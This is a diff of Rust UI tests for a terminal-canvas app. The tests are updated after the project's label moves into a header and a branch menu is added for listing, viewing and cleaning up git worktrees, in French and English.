@@ -62,6 +62,36 @@ fn ctrl_shift(h: &Harness<'_, App>, key: Key) {
     h.key_press_modifiers(Modifiers::CTRL | Modifiers::SHIFT, key);
 }
 
+/// Opens the menu of the header's branch button (the project's folder is on `main`).
+fn branch_menu(h: &mut Harness<'_, App>) {
+    h.get_by_label_contains(&(i18n::t().branch_button_a11y)("main", "")).click();
+    steps(h, 3);
+    assert!(h.query_by_label("Worktrees").is_some(), "the branch menu is open");
+}
+
+/// Asks to close the open project, from its menu in the header.
+fn ask_to_close(h: &mut Harness<'_, App>, name: &str) {
+    h.get_by_label(&project_menu(name)).click();
+    steps(h, 3);
+    h.get_by_label(i18n::t().close_group_menu).click();
+    steps(h, 3);
+}
+
+/// Accessibility names of the open project's name and of its menu, in the header.
+fn project_title(name: &str) -> String {
+    (i18n::t().project_title_a11y)(name)
+}
+
+fn project_menu(name: &str) -> String {
+    (i18n::t().project_menu_a11y)(name)
+}
+
+/// The header: the bar above the canvas and its second row.
+fn header_rect(h: &Harness<'_, App>) -> Rect {
+    let canvas = h.state().viewport();
+    Rect::from_min_max(pos2(canvas.min.x, 0.0), pos2(h.ctx.content_rect().max.x, 52.0))
+}
+
 #[test]
 fn toolbar_button_creates_and_focuses_a_terminal() {
     let dir = temp_dir("button");
@@ -302,7 +332,7 @@ fn drag(h: &mut Harness<'_, App>, from: Pos2, to: Pos2) {
 }
 
 #[test]
-fn a_project_space_shows_every_group_of_its_chain_in_one_row_under_its_label() {
+fn the_header_shows_every_group_of_the_chain_in_one_row() {
     let dir = temp_dir("wire-chip");
     let mut h = harness(&dir);
     let (api, web) = two_linked_groups(&mut h);
@@ -315,8 +345,8 @@ fn a_project_space_shows_every_group_of_its_chain_in_one_row_under_its_label() {
     let (db_chip, web_chip) = (widget_rect(&h, &linked_chip("db")), widget_rect(&h, &linked_chip("web")));
     assert!(h.query_by_label(&linked_chip("alone")).is_none());
     assert!((db_chip.min.y - web_chip.min.y).abs() < 1.0 && db_chip.max.x < web_chip.min.x, "one row, by name: {db_chip:?} {web_chip:?}");
-    let label = widget_rect(&h, "Fermer le groupe api");
-    assert!(db_chip.min.y > label.max.y && db_chip.min.y < label.max.y + 20.0, "right under the label: {label:?} {db_chip:?}");
+    let title = widget_rect(&h, &project_title("api"));
+    assert!(header_rect(&h).contains_rect(db_chip) && db_chip.min.x > title.max.x, "in the header, after the name: {title:?} {db_chip:?}");
 
     h.get_by_label(&linked_chip("db")).click();
     steps(&mut h, 3);
@@ -325,16 +355,15 @@ fn a_project_space_shows_every_group_of_its_chain_in_one_row_under_its_label() {
 }
 
 #[test]
-fn the_linked_groups_stay_under_the_pinned_bar() {
+fn the_linked_groups_stay_in_the_header() {
     let dir = temp_dir("wire-chip-grid");
     let mut h = harness_in(&dir, Lang::En);
     let (api, web) = two_linked_groups(&mut h);
     h.state_mut().dispatch(vec![Event::AddWire(api.clone(), web.clone())]);
     ctrl_shift(&h, Key::Num1);
     steps(&mut h, 45);
-    let bar = widget_rect(&h, "Close group api");
     let chip = widget_rect(&h, &linked_chip("web"));
-    assert!(chip.min.y > bar.max.y && chip.min.y < bar.max.y + 20.0 && chip.min.x < bar.min.x + 200.0, "under the pinned bar: {bar:?} {chip:?}");
+    assert!(header_rect(&h).contains_rect(chip), "{chip:?}");
     // Still there wherever the camera goes.
     h.state_mut().world.camera.center += Vec2::new(3000.0, 2000.0);
     steps(&mut h, 2);
@@ -677,8 +706,8 @@ fn a_row_dragged_to_the_edge_scrolls_a_long_list() {
 #[test]
 fn right_clicking_a_row_offers_the_group_menu_and_the_sort() {
     for (lang, entries, sort) in [
-        (Lang::Fr, ["Nouveau terminal ici", "Renommer (double-clic sur le titre)", "Dossier lié…", "Fermer le groupe et ses terminaux…"], "Trier les groupes de A à Z"),
-        (Lang::En, ["New terminal here", "Rename (double-click the title)", "Linked folder…", "Close the group and its terminals…"], "Sort groups A to Z"),
+        (Lang::Fr, ["Nouveau terminal ici", "Renommer (double-clic sur le titre)", "Dossier lié…", "Fermer le projet et ses terminaux…"], "Trier les groupes de A à Z"),
+        (Lang::En, ["New terminal here", "Rename (double-click the title)", "Linked folder…", "Close the project and its terminals…"], "Sort groups A to Z"),
     ] {
         let dir = temp_dir(&format!("project-row-menu-{lang:?}"));
         let mut h = harness_in(&dir, lang);
@@ -703,7 +732,7 @@ fn right_clicking_a_row_offers_the_group_menu_and_the_sort() {
         right_click_at(&mut h, square);
         h.get_by_label(entries[3]).click();
         steps(&mut h, 3);
-        assert!(h.query_by_label(if lang == Lang::Fr { "Fermer le groupe « web » ?" } else { "Close the group “web”?" }).is_some(), "{lang:?}");
+        assert!(h.query_by_label(if lang == Lang::Fr { "Fermer le projet « web » ?" } else { "Close the project “web”?" }).is_some(), "{lang:?}");
     }
 }
 
@@ -786,12 +815,12 @@ fn the_rail_opens_a_project_in_one_click() {
     assert_eq!(h.state().world.space.as_deref(), Some("p-infra"));
     assert!(sees_whole(&h, project_rect(&h, "p-infra")), "the project is framed as soon as it opens");
     assert_eq!((shown(&h), in_rail(&h)), ([false, true], [false, true]), "one project at a time");
-    assert!(h.query_by_label("Fermer le groupe api").is_none(), "the other projects' frames are hidden");
+    assert!(h.query_by_label(&project_menu("api")).is_none(), "the other projects' frames are hidden");
     // Even looking exactly where the others are, nothing shows up or can be clicked.
     h.state_mut().world.camera = tcanvas::shell::world::Camera { center: pos2(600.0, 400.0), zoom: 1.0 };
     steps(&mut h, 2);
     assert_eq!(shown(&h), [false, false]);
-    assert!(h.query_by_label("Fermer le groupe api").is_none());
+    assert!(h.query_by_label(&project_menu("api")).is_none());
     // Its row again: framed again. Its terminal's: there, with the keyboard.
     steps(&mut h, 30);
     h.get_by_label(&project_row("infra")).click();
@@ -804,7 +833,7 @@ fn the_rail_opens_a_project_in_one_click() {
     h.get_by_label(&project_row("api")).click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.space.as_deref(), Some("p-api"));
-    assert!(h.query_by_label("Fermer le groupe infra").is_none());
+    assert!(h.query_by_label(&project_menu("infra")).is_none());
     assert_eq!(shown(&h), [true, false]);
 }
 
@@ -897,8 +926,7 @@ fn the_open_project_and_its_view_survive_a_restart() {
 }
 
 fn double_click_project_title(h: &mut Harness<'_, App>, id: &str) {
-    let close = widget_rect(h, &format!("Fermer le groupe {}", project_name(h, id)));
-    let p = pos2(close.min.x - 12.0, close.center().y);
+    let p = widget_rect(h, &project_title(&project_name(h, id))).center();
     for _ in 0..2 {
         h.drag_at(p);
         h.step();
@@ -1048,7 +1076,7 @@ fn ctrl_shift_w_without_focus_does_nothing() {
 }
 
 #[test]
-fn closing_a_group_closes_its_terminals_after_confirmation() {
+fn closing_the_project_is_in_its_menu_and_asks_first() {
     let dir = temp_dir("close-group");
     let mut h = harness(&dir);
     let rect = Rect::from_min_size(pos2(-600.0, -300.0), Vec2::new(1300.0, 500.0));
@@ -1060,15 +1088,13 @@ fn closing_a_group_closes_its_terminals_after_confirmation() {
     h.state_mut().dispatch(vec![Event::AddWire(group.clone(), other.clone())]);
     steps(&mut h, 2);
 
-    h.get_by_label("Fermer le groupe disposable").click();
-    steps(&mut h, 3);
-    assert!(h.query_by_label("Fermer le groupe « disposable » ?").is_some(), "confirmation shown");
+    ask_to_close(&mut h, "disposable");
+    assert!(h.query_by_label("Fermer le projet « disposable » ?").is_some(), "confirmation shown");
     h.get_by_label("Annuler").click();
     steps(&mut h, 3);
     assert_eq!(h.state().world.cards.len(), 3);
 
-    h.get_by_label("Fermer le groupe disposable").click();
-    steps(&mut h, 3);
+    ask_to_close(&mut h, "disposable");
     h.get_by_label("Tout fermer").click();
     steps(&mut h, 3);
     let app = h.state();
@@ -1260,7 +1286,7 @@ fn diff_requests(h: &Harness<'_, App>) -> Vec<String> {
 }
 
 #[test]
-fn linking_a_folder_from_the_label_opens_new_terminals_there_and_watches_it() {
+fn linking_a_folder_from_the_header_opens_new_terminals_there_and_watches_it() {
     let dir = temp_dir("link-folder");
     let mut h = harness(&dir);
     add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(1400.0, 500.0)));
@@ -1512,7 +1538,7 @@ fn linked_groups(h: &mut Harness<'_, App>) {
 }
 
 #[test]
-fn the_toolbar_stays_two_rows_high_in_an_open_project() {
+fn the_header_and_its_second_row_keep_their_height() {
     let dir = temp_dir("toolbar-height");
     let mut h = harness(&dir);
     linked_groups(&mut h);
@@ -1523,11 +1549,11 @@ fn the_toolbar_stays_two_rows_high_in_an_open_project() {
     h.get_by_label(&project_row("api")).click();
     for _ in 0..30 {
         h.step();
-        assert!(h.state().viewport().min.y < 70.0, "bar too tall: {:?}", h.state().viewport());
+        assert!((h.state().viewport().min.y - 86.0).abs() <= 1.0, "52 points, then one row: {:?}", h.state().viewport());
     }
     assert!(h.query_by_label("Ouvrir le projet site-web, fichiers en cours d'écriture").is_some());
     let button = h.get_by_label("Terminal").rect();
-    assert!(button.max.y < 70.0, "\"Terminal\" visible at the top: {button:?}");
+    assert!(header_rect(&h).contains_rect(button), "\"Terminal\" visible at the top: {button:?}");
 }
 
 /// Icons are drawn: assistive tools read words only, and tell two buttons of one bar apart.
@@ -1603,8 +1629,8 @@ fn every_way_to_open_a_terminal_works_inside_an_open_group() {
     let count = |h: &Harness<'_, App>| h.state().world.members("p-api").count();
     let newest = |h: &Harness<'_, App>| h.state().world.cards.last().unwrap().clone();
 
-    // 1. The group label's button.
-    h.get_by_label("Nouveau terminal dans le groupe api").click();
+    // 1. The header's button.
+    h.get_by_label("Terminal").click();
     steps(&mut h, 45);
     assert_eq!(count(&h), 2);
     let card = newest(&h);
@@ -1612,8 +1638,10 @@ fn every_way_to_open_a_terminal_works_inside_an_open_group() {
     let first_rect = h.state().world.card(&first).unwrap().rect;
     assert!(card.rect.min.x > first_rect.max.x && !card.rect.intersects(first_rect), "placed next to it, without overlap");
 
-    // 2. "+ Terminal" in the top bar, and 3. Ctrl+Shift+N: in the open group.
-    h.get_by_label("Terminal").click();
+    // 2. The project's menu, and 3. Ctrl+Shift+N: in the open group.
+    h.get_by_label(&project_menu("api")).click();
+    steps(&mut h, 3);
+    h.get_by_label("Nouveau terminal ici").click();
     steps(&mut h, 45);
     ctrl_shift(&h, Key::N);
     steps(&mut h, 45);
@@ -1723,7 +1751,7 @@ fn terminals_opened_in_a_group_never_overlap_and_leave_the_other_groups_alone() 
     let before = h.state().world.card(&w).unwrap().rect;
     steps(&mut h, 3);
     for _ in 0..3 {
-        h.get_by_label("Nouveau terminal dans le groupe api").click();
+        h.get_by_label("Terminal").click();
         steps(&mut h, 45);
     }
     let world = &h.state().world;
@@ -1872,7 +1900,7 @@ fn pasting_an_image_pastes_the_path_of_a_saved_png() {
 }
 
 #[test]
-fn the_changes_badge_opens_the_panel_on_diffs_and_commits() {
+fn the_changes_button_opens_the_panel_on_diffs_and_commits() {
     let dir = temp_dir("changes-badge");
     let mut h = harness(&dir);
     add_project(&mut h, "api", Rect::from_min_size(Pos2::ZERO, Vec2::new(1000.0, 500.0)));
@@ -1889,7 +1917,7 @@ fn the_changes_badge_opens_the_panel_on_diffs_and_commits() {
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Changes(set))]);
     steps(&mut h, 2);
 
-    h.get_by_label("Changements du groupe api").click();
+    h.get_by_label("Changements (0)").click();
     steps(&mut h, 3);
     assert!(h.state().world.changes_open);
     assert!(h.query_by_label("Rien en cours : tout est commité.").is_some());
@@ -1950,12 +1978,8 @@ fn the_open_group_is_the_whole_canvas() {
     steps(&mut h, 45);
     assert!(h.query_by_label("Grille libre").is_none(), "not an option");
 
-    // The label is a bar pinned at the top left of the canvas, whatever the camera.
-    let vp = h.state().viewport();
-    let pinned = |h: &Harness<'_, App>| {
-        let close = widget_rect(h, "Fermer le groupe api");
-        close.min.y < vp.min.y + 50.0 && close.min.x < vp.min.x + 400.0
-    };
+    // Its name is in the header, above the canvas, whatever the camera.
+    let pinned = |h: &Harness<'_, App>| header_rect(h).contains_rect(widget_rect(h, &project_title("api")));
     assert!(pinned(&h));
     h.state_mut().world.camera.center += Vec2::new(3000.0, 2000.0);
     steps(&mut h, 2);
@@ -1968,8 +1992,8 @@ fn the_open_group_is_the_whole_canvas() {
     assert_eq!(group_of(&h, &b).as_deref(), Some("p-api"));
     assert_eq!(project_rect(&h, "p-api"), members_fit(&h, "p-api"));
 
-    // The pinned bar still renames the group.
-    let title = widget_rect(&h, "Fermer le groupe api").min - Vec2::new(40.0, -8.0);
+    // The header renames the group.
+    let title = widget_rect(&h, &project_title("api")).center();
     for _ in 0..2 {
         h.drag_at(title);
         h.step();
@@ -1994,7 +2018,7 @@ fn an_open_group_offers_no_free_grid_option_in_english() {
     h.get_by_label(&project_row("api")).click();
     steps(&mut h, 3);
     assert!(h.query_by_label("Free grid").is_none());
-    assert!(h.query_by_label("Close group api").is_some(), "the group is open");
+    assert!(h.query_by_label(&project_title("api")).is_some(), "the group is open");
 }
 
 #[test]
@@ -2555,16 +2579,17 @@ fn shop_group(h: &mut Harness<'_, App>) -> (String, String) {
 }
 
 #[test]
-fn the_worktrees_strip_lists_the_repository_and_its_terminals() {
+fn the_branch_menu_lists_the_repository_and_its_terminals() {
     let dir = temp_dir("worktrees");
     let mut h = harness(&dir);
     let (main, nested) = shop_group(&mut h);
-    assert!(h.query_by_label_contains("worktrees").is_none(), "nothing before the agent answers");
+    assert!(h.query_by_label_contains("Branche main").is_none(), "nothing before the agent answers");
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
 
-    assert!(h.query_by_label("3 worktrees").is_some());
-    for label in ["copie principale", "invoices", "shop-taxes", "feat/invoices", "↑6 ↓12", "fusionnée", "aucun terminal"] {
+    assert!(h.query_by_label("Branche main et 2 autres, 1 à relire, 1 à nettoyer, 1 avec des modifications non commitées").is_some());
+    branch_menu(&mut h);
+    for label in ["main", "copie principale", "Modifications non commitées", "invoices", "shop-taxes", "feat/invoices", "↑6 ↓12", "fusionnée", "aucun terminal", "taxes", "front", "pdf"] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
     // Each terminal under its worktree, the nested one under the linked worktree.
@@ -2578,12 +2603,13 @@ fn the_worktrees_strip_lists_the_repository_and_its_terminals() {
     assert!(card.contains_rect(badge) && badge.max.y <= card.min.y + 28.0 * h.state().world.camera.zoom + 1.0, "in the title bar: {badge:?} {card:?}");
     assert!(h.query_by_label("Branche : main").is_some());
 
-    // Clicking a terminal in the strip flies to it.
+    // Clicking a terminal in the menu flies to it.
     h.get_by_label("pdf").click();
     steps(&mut h, 60);
     assert_eq!(h.state().world.focused.as_deref(), Some(nested.as_str()));
+    assert!(h.query_by_label("Worktrees").is_none(), "the menu closes");
 
-    // With only the main checkout left, the strip goes away; the badge stays.
+    // With only the main checkout left, the button says its branch alone; the badge stays.
     let only_main = protocol::WorktreeList {
         key: "p-shop".into(),
         repo: Some("/home/me/shop".into()),
@@ -2593,7 +2619,7 @@ fn the_worktrees_strip_lists_the_repository_and_its_terminals() {
     };
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Worktrees(only_main))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label_contains("worktrees").is_none());
+    assert!(h.query_by_label("Branche main").is_some());
     assert_eq!(h.query_all_by_label("Branche : main").count(), 2, "both terminals now in the main checkout");
     assert!(h.query_by_label_contains("Branche : feat/invoices").is_none());
 }
@@ -2614,65 +2640,27 @@ fn pan_by_hand(h: &mut Harness<'_, App>, by: Vec2) {
     assert_ne!(h.state().world.camera, camera, "the view moved");
 }
 
+/// Worktrees listed, gone or linked: the canvas keeps its place, framed or not.
 #[test]
-fn an_opened_group_is_framed_below_the_worktrees_strip() {
-    let dir = temp_dir("worktrees-framed");
-    let mut h = harness(&dir);
-    // A tall group: framed, it fills the canvas' height, its label right under the toolbar.
-    let id = add_project(&mut h, "shop", Rect::from_min_size(Pos2::ZERO, Vec2::new(1400.0, 1500.0)));
-    h.state_mut().world.projects[0].cwd = Some("/home/me/shop".into());
-    for (name, at) in [("front", pos2(40.0, 40.0)), ("pdf", pos2(700.0, 40.0)), ("logs", pos2(40.0, 1100.0))] {
-        let card = add_card(&mut h, name, at);
-        h.state_mut().world.card_mut(&card).unwrap().cwd = Some("/home/me/shop".into());
-    }
-    // A linked group: its chip takes a row between the label and the frame.
-    let web = add_project(&mut h, "web", Rect::from_min_size(pos2(5000.0, 0.0), Vec2::new(800.0, 500.0)));
-    h.state_mut().dispatch(vec![Event::AddWire(id.clone(), web), Event::EnterSpace(id)]);
-    // Already open (the first group always is): framed again by a short flight.
-    steps(&mut h, 45);
-    assert!(h.query_by_label(&linked_chip("web")).is_some());
-    // The agent's list arrives after the space was framed: the strip shows above the canvas.
-    h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
-    steps(&mut h, 3);
-    let strip = h.get_by_label("3 worktrees").rect();
-    let vp = h.state().viewport();
-    assert!(vp.min.y >= strip.max.y - 0.5, "the canvas starts below the strip: {vp:?} {strip:?}");
-    // The whole label bar of the group, from its number to its close button, below the strip.
-    for label in ["Fermer le groupe shop", "Dossier du groupe shop"] {
-        let r = h.get_by_label(label).rect();
-        assert!(r.min.y >= strip.max.y && vp.contains_rect(r), "{label} hidden: {r:?}, strip {strip:?}, canvas {vp:?}");
-    }
-    let frame = screen_of(&h, h.state().world.projects[0].rect);
-    assert!(vp.contains_rect(frame), "the whole group shows: {frame:?} in {vp:?}");
-}
-
-#[test]
-fn cards_stay_put_when_the_worktrees_strip_shows_or_hides() {
+fn cards_stay_put_when_worktrees_appear() {
     let dir = temp_dir("worktrees-still");
     let mut h = harness(&dir);
     let (main, _) = shop_group(&mut h);
-    // The user moved the view: from then on the cards stay where they are on screen.
-    pan_by_hand(&mut h, Vec2::new(40.0, -30.0));
     let on_screen = |h: &Harness<'_, App>| screen_of(h, h.state().world.card(&main).unwrap().rect);
-    let before = on_screen(&h);
-    let viewport = h.state().viewport();
-    h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
-    steps(&mut h, 3);
-    assert!(h.query_by_label("3 worktrees").is_some());
-    assert!(h.state().viewport().min.y > viewport.min.y, "the strip takes room above the canvas");
-    assert!((on_screen(&h).min - before.min).length() < 0.5, "moved: {before:?} -> {:?}", on_screen(&h));
-    // And back when the linked worktrees are gone.
-    let only_main = protocol::WorktreeList {
-        key: "p-shop".into(),
-        repo: Some("/home/me/shop".into()),
-        default_branch: Some("main".into()),
-        worktrees: vec![worktree("/home/me/shop", true, "main")],
-        merged_branches: vec![],
-    };
-    h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Worktrees(only_main))]);
-    steps(&mut h, 3);
-    assert_eq!(h.state().viewport(), viewport);
-    assert!((on_screen(&h).min - before.min).length() < 0.5, "moved: {before:?} -> {:?}", on_screen(&h));
+    for moved in [false, true] {
+        if moved {
+            pan_by_hand(&mut h, Vec2::new(40.0, -30.0));
+        } else {
+            assert!(sees_whole(&h, project_rect(&h, "p-shop")), "framed under the header");
+        }
+        let (before, viewport) = (on_screen(&h), h.state().viewport());
+        for (list, others) in [(shop_worktrees("p-shop"), true), (only_main("p-shop"), false)] {
+            h.state_mut().dispatch(vec![list]);
+            steps(&mut h, 3);
+            assert_eq!(h.query_by_label("Branche main").is_none(), others, "the button says so");
+            assert_eq!((h.state().viewport(), on_screen(&h)), (viewport, before), "moved by hand: {moved}");
+        }
+    }
 }
 
 fn worktree_changes(key: &str, root: &str, branch: &str, file: &str) -> Event {
@@ -2680,8 +2668,16 @@ fn worktree_changes(key: &str, root: &str, branch: &str, file: &str) -> Event {
     Event::Agent(AgentEvent::Changes(protocol::ChangeSet { root: Some(root.into()), branch: Some(branch.into()), ..set }))
 }
 
+/// The worktrees the open branch menu marks as shown in the panel.
+fn marked_worktrees(h: &Harness<'_, App>) -> Vec<String> {
+    use egui_kittest::kittest::NodeT as _;
+    let pressed = |n: &egui_kittest::Node<'_>| n.accesskit_node().toggled() == Some(egui::accesskit::Toggled::True);
+    let names = ["copie principale", "invoices", "shop-taxes"];
+    names.into_iter().filter(|name| h.query_by_label(name).is_some_and(|n| pressed(&n))).map(String::from).collect()
+}
+
 #[test]
-fn clicking_a_worktree_shows_its_changes() {
+fn the_branch_menu_lists_worktrees_and_opens_their_changes() {
     use tcanvas::features::changes::view_key;
     let dir = temp_dir("worktrees-view");
     let mut h = harness(&dir);
@@ -2690,6 +2686,8 @@ fn clicking_a_worktree_shows_its_changes() {
     steps(&mut h, 3);
     assert!(!h.state().world.changes_open);
 
+    branch_menu(&mut h);
+    assert_eq!(marked_worktrees(&h), Vec::<String>::new(), "the panel is closed");
     h.get_by_label("invoices").click();
     steps(&mut h, 3);
     assert!(h.state().world.changes_open, "the panel opens");
@@ -2699,14 +2697,16 @@ fn clicking_a_worktree_shows_its_changes() {
     h.state_mut().dispatch(vec![worktree_changes(&key, path, "feat/invoices", "pdf.rs")]);
     steps(&mut h, 3);
     assert!(h.query_by_label(path).is_some());
-    assert_eq!(h.query_all_by_label("feat/invoices").count(), 2, "in the strip and the panel");
+    assert_eq!(h.query_all_by_label("feat/invoices").count(), 1, "in the panel");
     assert!(h.query_by_label("pdf.rs").is_some());
     assert!(h.query_by_label("front.rs").is_none(), "not the main checkout's files");
     assert!(h.state().agent_sent().contains(&protocol::AgentCmd::Diff { key: key.clone(), file: "pdf.rs".into() }));
-    // The group's Δ badge still counts its own folder.
+    // The group's own count is still that of its folder.
     assert_eq!(h.state().world.change_counts.get("p-shop"), Some(&1));
 
     // The main checkout (it holds the group's folder) brings the group's folder back.
+    branch_menu(&mut h);
+    assert_eq!(marked_worktrees(&h), ["invoices"]);
     h.get_by_label("copie principale").click();
     steps(&mut h, 3);
     assert!(h.query_by_label("front.rs").is_some());
@@ -2721,7 +2721,8 @@ fn the_worktree_hint_in_english() {
     shop_group(&mut h);
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
-    let at = h.get_by_label("invoices").rect().center();
+    branch_menu(&mut h);
+    let at = h.get_by_label("feat/invoices").rect().center();
     h.hover_at(at);
     steps(&mut h, 60);
     assert!(h.query_by_label_contains("Show the changes of this worktree").is_some());
@@ -2736,21 +2737,31 @@ fn relinking_the_same_folder_keeps_the_worktrees() {
     steps(&mut h, 3);
     h.state_mut().dispatch(vec![Event::SetProjectCwd("p-shop".into(), Some("/home/me/shop".into()))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("3 worktrees").is_some(), "same folder: strip kept");
+    assert!(h.query_by_label_contains("Branche main et 2 autres").is_some(), "same folder: worktrees kept");
     assert!(h.query_by_label("Branche : feat/invoices · invoices").is_some(), "badges kept");
     h.state_mut().dispatch(vec![Event::SetProjectCwd("p-shop".into(), Some("/home/me/blog".into()))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("3 worktrees").is_none(), "another folder: wait for its own list");
+    assert!(h.query_by_label_contains("Branche main").is_none(), "another folder: wait for its own list");
 }
 
 #[test]
-fn the_worktrees_strip_in_english() {
+fn the_branch_menu_in_english() {
     let dir = temp_dir("worktrees-en");
     let mut h = harness_in(&dir, Lang::En);
     shop_group(&mut h);
     h.state_mut().dispatch(vec![shop_worktrees("p-shop")]);
     steps(&mut h, 3);
-    for label in ["3 worktrees", "main checkout", "merged", "no terminal", "Branch: main", "Branch: feat/invoices · invoices"] {
+    branch_menu(&mut h);
+    for label in [
+        "Branch main and 2 more, 1 to review, 1 to clean up, 1 with uncommitted changes",
+        "main checkout",
+        "merged",
+        "no terminal",
+        "New worktree…",
+        "Clean up worktrees (1)…",
+        "Branch: main",
+        "Branch: feat/invoices · invoices",
+    ] {
         assert!(h.query_by_label(label).is_some(), "{label} missing");
     }
 }
@@ -2812,6 +2823,7 @@ fn cleanup_window(h: &mut Harness<'_, App>, list: Event, button: &str) {
     shop_group(h);
     h.state_mut().dispatch(vec![list]);
     steps(h, 3);
+    branch_menu(h);
     h.get_by_label(button).click();
     steps(h, 3);
     assert!(h.state().worktrees.cleanup_open());
@@ -2846,12 +2858,12 @@ fn measured_all(h: &mut Harness<'_, App>, paths: &[&str]) {
 fn a_merged_worktree_is_removed_only_after_confirmation() {
     let dir = temp_dir("cleanup");
     let mut h = harness(&dir);
-    cleanup_window(&mut h, shop_worktrees("p-shop"), "1 à nettoyer");
+    cleanup_window(&mut h, shop_worktrees("p-shop"), "Nettoyer les worktrees (1)…");
     assert!(h.query_by_label("Nettoyer les worktrees - shop").is_some(), "titled with its group");
     assert!(h.query_by_label("Supprimables sans risque").is_some() && h.query_by_label("Conservés").is_some());
     // The kept ones, with their reason.
     assert!(h.query_by_label("pas fusionnée dans main").is_some(), "invoices: unmerged");
-    assert_eq!(h.query_all_by_label("copie principale").count(), 3, "in the strip, then its name and its reason in the window");
+    assert_eq!(h.query_all_by_label("copie principale").count(), 2, "its name and its reason");
 
     // Sizes: asked when the window opens, for the removable ones only.
     let sizes: Vec<_> = h.state().agent_sent().iter().filter(|c| matches!(c, protocol::AgentCmd::WorktreeSizes { .. })).cloned().collect();
@@ -2917,7 +2929,7 @@ fn bulk_removal_lists_everything_and_the_branch_option_is_honored() {
     let behind = protocol::Worktree { merged: Some(true), branch_deletable: false, ..worktree("/home/me/shop-behind", false, "behind") };
     list.worktrees.extend([extra, gone, behind]);
     list.merged_branches = vec![protocol::MergedBranch { name: "fix/typo".into(), last_commit: None }];
-    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "3 à nettoyer");
+    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "Nettoyer les worktrees (5)…");
     assert!(h.query_by_label("dossier disparu : à élaguer").is_some());
     assert!(h.query_by_label("fix/typo").is_some());
 
@@ -2969,12 +2981,13 @@ fn a_terminal_moving_in_takes_a_worktree_off_the_list() {
     let mut h = harness(&dir);
     let Event::Agent(AgentEvent::Worktrees(mut list)) = shop_worktrees("p-shop") else { unreachable!() };
     list.worktrees.push(protocol::Worktree { merged: Some(true), ..worktree("/home/me/shop-ship", false, "ship") });
-    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "2 à nettoyer");
+    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "Nettoyer les worktrees (2)…");
     let id = h.state().world.cards[0].id.clone();
     h.state_mut().world.card_mut(&id).unwrap().cwd = Some("/home/me/shop-ship/src".into());
     steps(&mut h, 3);
-    assert!(h.query_by_label("1 à nettoyer").is_some());
     assert!(h.query_by_label("un terminal y est ouvert").is_some());
+    branch_menu(&mut h);
+    assert!(h.query_by_label("Nettoyer les worktrees (1)…").is_some());
 }
 
 #[test]
@@ -2985,7 +2998,7 @@ fn a_long_confirmation_scrolls_and_keeps_its_buttons_on_screen() {
     for i in 0..24 {
         list.worktrees.push(protocol::Worktree { merged: Some(true), ..worktree(&format!("/home/me/shop-feature-{i:02}"), false, &format!("feature/{i:02}")) });
     }
-    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "25 à nettoyer");
+    cleanup_window(&mut h, Event::Agent(AgentEvent::Worktrees(list)), "Nettoyer les worktrees (25)…");
     h.get_by_label("Tout supprimer (25)…").click();
     steps(&mut h, 2);
     let paths: Vec<String> = std::iter::once("/home/me/shop-taxes".to_string()).chain((0..24).map(|i| format!("/home/me/shop-feature-{i:02}"))).collect();
@@ -3016,24 +3029,50 @@ fn a_lone_main_checkout_with_merged_branches() {
     };
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Worktrees(list))]);
     steps(&mut h, 3);
-    assert!(h.query_by_label("1 worktree").is_some(), "singular");
-    h.get_by_label("Nettoyer").click();
+    assert!(h.query_by_label("Branche main, 1 à nettoyer").is_some(), "said without opening the menu");
+    branch_menu(&mut h);
+    h.get_by_label("Nettoyer les worktrees (1)…").click();
     steps(&mut h, 3);
     assert!(h.query_by_label("fix/typo").is_some());
 }
 
+/// Fifteen worktrees with long branch names: the list scrolls, everything in it is reachable, and
+/// the rows under it stay in the window.
 #[test]
-fn terminal_buttons_take_clicks_in_an_overflowing_strip() {
-    let dir = temp_dir("cleanup-overflow");
+fn the_branch_menu_stays_usable_with_many_worktrees() {
+    let dir = temp_dir("many-worktrees");
     let mut h = harness(&dir);
     let (_, nested) = shop_group(&mut h);
     let Event::Agent(AgentEvent::Worktrees(mut list)) = shop_worktrees("p-shop") else { unreachable!() };
-    for i in 0..6 {
-        list.worktrees.push(worktree(&format!("/home/me/shop-a-rather-long-feature-name-{i}"), false, &format!("feature/a-rather-long-branch-{i}")));
+    let branch = |i: usize| format!("feature/a-rather-long-branch-name-that-never-fits-in-a-menu-{i:02}");
+    for i in 0..12 {
+        list.worktrees.insert(1, worktree(&format!("/home/me/shop-a-rather-long-feature-name-{i:02}"), false, &branch(i)));
     }
+    let last = list.worktrees.iter_mut().find(|w| w.path.ends_with("shop-taxes")).unwrap();
+    (last.locked, last.lock_reason) = (true, Some("on a USB drive".into()));
     h.state_mut().dispatch(vec![Event::Agent(AgentEvent::Worktrees(list))]);
+    h.set_size(Vec2::new(1000.0, 600.0));
     steps(&mut h, 3);
-    // The strip overflows (its scroll bar shows), and the terminal button still takes the click.
+    branch_menu(&mut h);
+    let window = Rect::from_min_size(Pos2::ZERO, Vec2::new(1000.0, 600.0));
+    for row in ["Nouveau worktree…", "Nettoyer les worktrees…"] {
+        assert!(window.contains_rect(widget_rect(&h, row)), "{row}: {:?}", widget_rect(&h, row));
+    }
+    // A branch cut in its row is whole on hover.
+    let at = widget_rect(&h, &branch(11)).center();
+    h.hover_at(at);
+    steps(&mut h, 60);
+    assert!(h.query_all_by_label_contains(&branch(11)).count() >= 2, "its row, then its hint");
+    // Scrolled to the end: the last rows take their clicks.
